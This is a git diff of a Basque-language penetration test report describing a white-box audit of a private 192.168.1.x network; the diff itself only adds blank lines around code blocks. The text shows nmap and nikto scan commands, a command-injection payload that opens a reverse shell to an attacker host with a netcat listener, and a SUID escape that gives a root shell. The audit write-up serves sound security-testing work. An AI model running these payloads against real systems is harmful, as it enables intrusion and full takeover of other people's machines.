@@ -20,6 +20,7 @@
 ---
 
 ## 2. Kutxa Zuriko (White Box) Ahultasun Auditoria
+
 ```mermaid
 flowchart LR
     F1["1. Fasea: Helburuak eta Mugak Zehaztu"] --> F2["2. Fasea: Informazio Bilketa eta Eskaneatzea"]
@@ -37,6 +38,7 @@ flowchart LR
 ### 2.2. 2. Fasea: Informazio Bilketa (Reconnaissance & Scanning)
 * **Tresnak:** Nmap, Nessus / OpenVAS, Nikto.
 * **Exekuzio Komandoak:**
+
 ```bash
 # Ostalariak eta ataka irekiak aurkitu
 nmap -sS -sV -O -p- --open 192.168.1.0/24 -oA nmap_lan_scan
@@ -44,6 +46,7 @@ nmap -sS -sV -O -p- --open 192.168.1.0/24 -oA nmap_lan_scan
 # Web zerbitzuen ahultasunak aztertu
 nikto -h http://192.168.1.80
 ```
+
 * **Makina guztietako Ataken eta Bertsioen Emaitzak:**
   - `192.168.1.10`: 53 (DNS), 88 (Kerberos), 389 (LDAP), 445 (SMB)
   - `192.168.1.20`: 80 (HTTP), 443 (HTTPS), 3306 (MySQL baimenduentzat)
@@ -81,17 +84,21 @@ nikto -h http://192.168.1.80
 #### Proba 2: Web Command Injection bidez Reverse Shell Lortzea (Arrakastatsua)
 * **Payload:** `; bash -i >& /dev/tcp/192.168.1.50/4444 0>&1`
 * **Exekuzioa (Erasotzailearen makinan entzuten):**
+
 ```bash
 nc -lvnp 4444
 ```
+
 * **Emaitza:** Arrakastatsua. Erasotzaileak `www-data` erabiltzailearen shell interaktiboa lortu du.
 
 #### Proba 3: Post-Ustiapena - Baimenak Goratzea SUID Bidez (Privilege Escalation)
 * **Komandoa:**
+
 ```bash
 find / -name root_flag.txt -exec /bin/sh -p \;
 # Emaitza: whoami -> root
 ```
+
 * **Emaitza:** Arrakastatsua. `root` erabiltzaile nagusiaren kontrol osoa eskuratu da.
 * **Ebidentziak:**
 > *(Gehitu hemen Netcat konexioaren eta root bihurtutako terminalaren argazkiak)*
